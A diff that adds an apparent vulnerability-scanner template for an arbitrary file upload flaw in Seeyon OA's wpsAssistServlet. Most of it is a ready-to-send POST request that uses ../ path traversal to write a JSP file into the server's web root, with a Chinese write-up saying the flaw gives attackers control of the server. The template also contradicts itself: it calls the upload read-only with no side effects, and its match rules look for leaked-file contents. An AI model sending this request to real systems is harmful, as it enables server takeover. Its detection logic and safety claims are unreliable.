@@ -1,0 +1,72 @@
+Id:
+VulnIde: 'vuln-Tss-0057-2'
+Name: '致远OA wpsAssistServlet任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/seeyon/wpsAssistServletflag=save&realFileType=../../../../ApacheJetspeed/webapps/ROOT/topsec.jsp&fileId=2'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=59229605f98b8cf290a7b8908b34616b
+    PostData: |-
+      --59229605f98b8cf290a7b8908b34616b
+      Content-Disposition: form-data; name="upload"; filename="123.xls"
+      Content-Type: application/vnd.ms-excel
+      --59229605f98b8cf290a7b8908b34616b--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】漏洞描述
+
+  致远OA wpsAssistServlet接口存在任意文件上传漏洞，攻击者通过漏洞可以发送特定的请求包上传恶意文件，获取服务器权限。并且可上传至任意目录下，通过../执行切换目录。本文上传至根目录。
+
+  漏洞影响
+
+  致远OA A6、A8、A8N (V8.0SP2，V8.1，V8.1SP1)
+
+  致远OA G6、G6N (V8.1、V8.1SP1)
+
+  漏洞复现
+
+
+  POST /seeyon/wpsAssistServletflag=save&realFileType=../../../../ApacheJetspeed/webapps/ROOT/topsec.jsp&fileId=2 HTTP/1.1
+  Host:
+  Content-Length: 797
+  Content-Type: multipart/form-data; boundary=59229605f98b8cf290a7b8908b34616b
+  Accept-Encoding: gzip
+
+  --59229605f98b8cf290a7b8908b34616b
+  Content-Disposition: form-data; name="upload"; filename="123.xls"
+  Content-Type: application/vnd.ms-excel
+
+  --59229605f98b8cf290a7b8908b34616b--
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-1717）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
